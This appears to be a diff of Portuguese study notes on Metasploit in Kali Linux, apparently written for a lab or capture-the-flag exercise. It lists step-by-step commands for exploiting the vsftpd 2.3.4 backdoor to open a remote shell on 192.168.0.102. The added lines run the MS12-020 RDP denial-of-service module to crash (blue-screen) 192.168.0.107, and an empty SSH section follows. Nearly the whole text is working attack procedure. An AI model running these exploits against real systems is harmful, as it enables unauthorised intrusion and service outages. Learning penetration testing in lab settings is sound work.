@@ -6,9 +6,9 @@ Kali Linux
 
 #Explorando falhas no FTP
 msfconsole   # Chama o módulo msfconsole, ao aparecer > significa que você esta dentro do serviço
-search vsftpd   # chama a aplicação vsftpd
+search vsftpd   # informa os exploits para o protocólo vsftpd
 info exploit/unix/ftp/vsftpd_234_backdoor  # informações sobre o serviço de expoit vsftpd
-use exploit/unix/ftp/vsftpd_234_backdoor   # comando para usar o backdoor
+use exploit/unix/ftp/vsftpd_234_backdoor   # comando para entrar no exploits
 show options    # ver opções de uso do backdoor
 set rhosts 192.168.0.102   # configuração para o ip especificado ser o alvo
 show payloads  # mostra se a conexão pode ser estabelecida
@@ -16,7 +16,16 @@ set payload payload/cmd/unix/interact  # define a interação com o cmd interact
 show payloads #mostra como será criada a sessão de interação
 exploit #inicia a interação de exploração do hosts especificado, ele loga no hosts, se aparecer 
 # Command shell session 1 opened, significa que você conseguiu o acesso remoto. esse é u exemplo prático
-#de capture de flag
+#de capture de flag para sair digit exit
 
 #Ataque Dos no Windows RDP
+msfconsole 
+search rdp #infroma os exploradores rdp, copie o que será usado e cole colocando use na frente 
+use auxiliary/dos/windows/rdp/ms12_020_maxchannelids  # comando para entrar no exploit
+set rhosts 192.168.0.107 # configuração para o ip especificado ser o alvo
+run # para rodar o exploit e causar tela azul no hosts remoto
+
+
+# Explorando falhas no ssh
+
 
